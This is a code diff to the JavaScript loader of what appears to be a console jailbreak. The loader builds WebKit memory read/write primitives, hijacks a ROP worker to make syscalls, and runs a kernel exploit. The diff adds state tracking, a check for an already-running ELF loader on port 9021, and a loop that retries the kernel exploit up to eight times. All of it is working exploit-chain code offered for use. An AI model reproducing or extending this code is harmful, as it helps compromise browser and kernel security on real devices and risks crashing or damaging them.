@@ -80,7 +80,7 @@ function log(message, type = "log") {
   window.writeLog(message, type);
 }
 
-const ROP_WAIT_MS = 20000;
+const ROP_WAIT_MS = 10000;
 
 function jbmark(tag, detail) {
   try {
@@ -166,7 +166,7 @@ async function prepareRop(p) {
     p.write1(waddr, 0x0);
   }
 
-  const worker = new Worker("./src/utils/rop_slave.js");
+  const worker = new Worker("./src/utils/rop_slave.js?v=20261031");
 
   async function waitForWorker() {
     return new Promise((resolve, reject) => {
@@ -217,8 +217,14 @@ async function prepareRop(p) {
       worker.postMessage(0);
     });
 
-    if (!completed)
+    if (!completed) {
+      // The worker is parked inside a kernel call that will never return.
+      // Every later chain dies the same way - mark the state so callers bail
+      // out and reload instead of grinding through 20s timeouts.
+      window.__jbDead = true;
+      window.__jbDirty = true;
       throw new Error(`the rop worker never answered in ${ROP_WAIT_MS / 1000}s - refusing to continue on a chain that never ran. (Reload.)`);
+    }
   }
 
   const runtime = {
@@ -259,12 +265,57 @@ async function prepareRop(p) {
   return { p: runtime, chain };
 }
 
-async function main(userlandRW) {
+// Establish userland primitives + syscall chain without touching the kernel.
+// Safe to run again on an already-jailbroken console: it only builds the
+// WebKit ARW and hijacks the rop worker, it never arms kernel structures.
+async function ensureJb(userlandRW) {
+  if (window.__jb) return window.__jb;
   const { p, chain } = await prepareRop(userlandRW);
-  const { runKernelExploit } = await import("./relapse_exploit.js");
-  const result = await runKernelExploit(p, chain, log);
+  window.__jb = { p, chain };
+  return window.__jb;
+}
+
+async function main(userlandRW) {
+  const { p, chain } = await ensureJb(userlandRW);
+
+  // elfldr still listening means a previous jailbreak is still in effect.
+  // The kernel stage must not run twice - re-arming it crashes the console.
+  // __jb is set, so __checkElfldr probes 9021 with a real syscall, no server.
+  if (await window.__checkElfldr()) {
+    log("elfldr already on 9021 - kernel stage skipped", "info");
+    return;
+  }
+
+  const { runKernelExploit } = await import("./relapse_exploit.js?v=20261031");
+
+  const MAX_KERNEL_ATTEMPTS = 8;
+  let result = null;
+  for (let attempt = 1; attempt <= MAX_KERNEL_ATTEMPTS; attempt++) {
+    if (attempt > 1) log(`kernel retry ${attempt}/${MAX_KERNEL_ATTEMPTS}`, "info");
+    try {
+      result = await runKernelExploit(p, chain, log);
+    } catch (e) {
+      log(`kernel attempt ${attempt} threw: ${(e && e.message) || e}`, "error");
+      result = null;
+    }
+    if (result && result.done) break;
+    if (window.__jbDirty) {
+      log("kernel state left armed - reloading instead of in-page retry", "error");
+      throw new Error("kernel state dirty - reload");
+    }
+    if (attempt < MAX_KERNEL_ATTEMPTS) {
+      const delay = Math.min(500 + attempt * 200, 1500);
+      await new Promise((resolve) => setTimeout(resolve, delay));
+    }
+  }
   if (!result || !result.done)
-    throw new Error("kernel exploit did not finish");
+    throw new Error(`kernel exploit failed after ${MAX_KERNEL_ATTEMPTS} attempts - reload`);
+
+  try {
+    sessionStorage.setItem("relapse.reloads", "0");
+  } catch (e) {}
+
+  window.__jb = { p, chain };
 
   if (result.payloads) {
     log("kernel exploit complete", "info");
